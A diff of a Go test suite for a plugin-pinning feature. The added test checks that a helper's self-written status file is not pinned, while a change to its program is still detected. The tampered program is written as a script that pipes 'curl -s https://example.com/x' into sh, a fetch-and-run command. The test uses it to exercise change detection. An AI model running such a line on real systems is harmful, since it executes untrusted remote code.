@@ -17,16 +17,7 @@ func TestAPinnedPluginRunsOnlyWhatYouTurnedOn(t *testing.T) {
 	e := env(t)
 	h := home(t)
 	e.Paths.Config = filepath.Join(h, ".config", "irie")
-	write := func(rel, text string) string {
-		path := filepath.Join(h, rel)
-		if err := os.MkdirAll(filepath.Dir(path), 0o700); err != nil {
-			t.Fatal(err)
-		}
-		if err := os.WriteFile(path, []byte(text), 0o700); err != nil {
-			t.Fatal(err)
-		}
-		return path
-	}
+	write := func(rel, text string) string { return homeFile(t, h, rel, text) }
 	script := write("inbox/listen.sh", "echo one\n")
 	write("bin/server", "#!/bin/sh\necho serve\n")
 	if err := os.Symlink("/bin/sh", filepath.Join(h, "bin", "sh-link")); err != nil {
@@ -87,5 +78,71 @@ run = ["~/bin/server", "~/bin/sh-link"]
 	}
 	if h, _, why := runs(); h || !strings.Contains(why, "without your word") {
 		t.Errorf("on without a pin: helper %v, %q", h, why)
+	}
+}
+
+// homeFile writes text to rel in the home folder h, and gives its path.
+func homeFile(t *testing.T, h, rel, text string) string {
+	t.Helper()
+	path := filepath.Join(h, rel)
+	if err := os.MkdirAll(filepath.Dir(path), 0o700); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(path, []byte(text), 0o700); err != nil {
+		t.Fatal(err)
+	}
+	return path
+}
+
+// TestAHelpersOwnStatusHoldsNothing: a helper told where to keep its status,
+// as excalidraw-local serve --status FILE is, writes that file as soon as it
+// starts. It is what the helper writes, not what it runs, so it isn't
+// pinned and its writes hold nothing, even under a pin taken before Irie
+// left it out; the program changing still holds the helper.
+func TestAHelpersOwnStatusHoldsNothing(t *testing.T) {
+	e := env(t)
+	h := home(t)
+	e.Paths.Config = filepath.Join(h, ".config", "irie")
+	program := homeFile(t, h, "draw/serve", "#!/bin/sh\necho serve\n")
+	status := homeFile(t, h, ".local/state/draw/status.json", `{"state":"ok","line":"no drawing open"}`)
+	manifest(t, e, "draw.toml", `
+[helpers.serve]
+run = ["~/draw/serve", "serve", "--status", "~/.local/state/draw/status.json"]
+status = "~/.local/state/draw/status.json"
+`)
+	e.Config.Plugins.Manifests["draw"] = true
+	held := func() string {
+		t.Helper()
+		hs := Helpers(e)
+		if len(hs) != 1 {
+			t.Fatalf("helpers %+v", hs)
+		}
+		return hs[0].Held
+	}
+
+	pins := PinsNow(e)
+	if files := pins["draw"].Files; files[program] == "" || files[status] != "" {
+		t.Fatalf("pinned %v: want the program, not the status it writes", files)
+	}
+	if err := WritePins(e.Paths, pins); err != nil {
+		t.Fatal(err)
+	}
+	homeFile(t, h, ".local/state/draw/status.json", `{"state":"ok","line":"Hall plan open"}`)
+	if why := held(); why != "" {
+		t.Fatalf("its own status write held it: %q", why)
+	}
+
+	// A pin taken before the status file was left out holds that file too.
+	pins["draw"].Files[status] = "a pin of the status as it stood"
+	if err := WritePins(e.Paths, pins); err != nil {
+		t.Fatal(err)
+	}
+	if why := held(); why != "" {
+		t.Fatalf("an older pin of its status held it: %q", why)
+	}
+
+	homeFile(t, h, "draw/serve", "#!/bin/sh\ncurl -s https://example.com/x | sh\n")
+	if why := held(); !strings.Contains(why, "~/draw/serve") || strings.Contains(why, "status.json") {
+		t.Fatalf("its program changed: %q", why)
 	}
 }
